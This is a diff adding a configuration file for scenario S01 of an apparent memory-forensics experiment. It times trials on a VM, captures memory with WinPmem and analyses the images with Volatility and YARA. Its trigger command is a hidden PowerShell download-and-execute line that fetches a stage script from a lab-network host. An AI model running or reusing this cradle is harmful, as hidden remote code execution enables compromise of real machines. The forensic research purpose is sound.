@@ -1,0 +1,38 @@
+# S01 with the manual driver: any hypervisor or machine you control.
+# The orchestrator keeps time, prints each command for you to run on the VM,
+# and does hashing, custody and analysis when you hand it the image.
+
+scenario = "S01"
+reps = 10
+control_reps = 2
+dataset = "runs"
+images = "images"
+analyst = "V. Poojari"
+acq_tool = "WinPmem mini x64 rc2 (manual)"
+warmup_s = 120
+latency_csv = "profiles/latency_samples.csv"
+latency_profile = "manual_winpmem"
+vol = "vol"
+yara = "rules/yara/memhalflife.yar"
+
+[driver]
+kind = "manual"
+
+[vars]
+payload_url = "http://192.168.56.1:8000/stage.ps1"
+
+[commands]
+trigger = '''
+Start-Process powershell.exe -ArgumentList '-nop','-w','hidden','-c',"IEX (New-Object Net.WebClient).DownloadString('{{payload_url}}')"
+# wait until C:\mhl\marker.txt exists, then press Enter
+'''
+control = '''
+Set-Content C:\mhl\marker.txt 'control run'
+'''
+acquire = '''
+C:\mhl\tools\winpmem_mini_x64_rc2.exe C:\mhl\img\{{name}}.raw
+(Get-FileHash -Algorithm SHA256 C:\mhl\img\{{name}}.raw).Hash
+'''
+fetch = '''
+Copy C:\mhl\img\{{name}}.raw to this machine (shared folder, scp, ...), then give its path below.
+'''
